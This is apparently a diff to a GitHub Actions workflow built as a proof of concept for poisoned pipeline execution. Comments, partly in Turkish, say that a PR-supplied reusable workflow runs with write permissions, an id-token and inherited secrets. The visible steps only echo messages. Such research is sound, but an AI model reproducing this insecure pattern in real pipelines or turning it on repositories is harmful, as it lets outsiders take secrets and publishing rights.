@@ -2,26 +2,61 @@ name: PoC Build Installer - Windows
 
 on:
   pull_request:
+    branches:
+      - "**"
   workflow_dispatch:
 
-permissions:
-  id-token: write
-  contents: write
+concurrency:
+  group: ${{ github.event_name == 'pull_request' && format('{0}-{1}', github.workflow_ref, github.event.pull_request.number) || github.run_id }}
+  cancel-in-progress: true
 
+permissions:
+  contents: write
+  id-token: write
+  
 jobs:
   version:
+    # PPE PoC için şart: "uses" çağrısı PR context'inden çözülür
     uses: ./.github/workflows/reflow-version.yml
+    with:
+      release_type: ""
 
   build:
+    name: Build EXE (Minimal)
     runs-on: windows-2022
     needs: version
+    timeout-minutes: 20
+
     steps:
-      - uses: actions/checkout@v5
-      - run: echo "Attacker-controlled version workflow executed"
-    
+      - name: Checkout code
+        uses: actions/checkout@v5
+        with:
+          fetch-depth: 0
+
+      - name: Show version output
+        run: echo "Version = ${{ needs.version.outputs.chia-installer-version }}"
+
+      - name: Dummy build step for PoC
+        run: |
+          echo "Running PoC build..."
+          echo "This shows attacker-controlled workflow execution."
+
+      - name: Upload dummy artifact
+        uses: actions/upload-artifact@v5
+        with:
+          name: poc-artifact
+          path: .
+  
   publish:
-    needs: [version, build]
+    # PPE gösteriminin özü: PR'da attacker-controlled reusable workflow çalışır
+    name: Publish (PoC)
     uses: ./.github/workflows/reflow-publish-installer.yml
+    needs:
+      - version
+      - build
     with:
-      configuration: '{"test":"poc"}'
+      concurrency-name: windows
+      chia-installer-version: ${{ needs.version.outputs.chia-installer-version }}
+      chia-dev-version: ${{ needs.version.outputs.chia-dev-version }}
+      configuration: '{"test": "poc"}'
     secrets: inherit
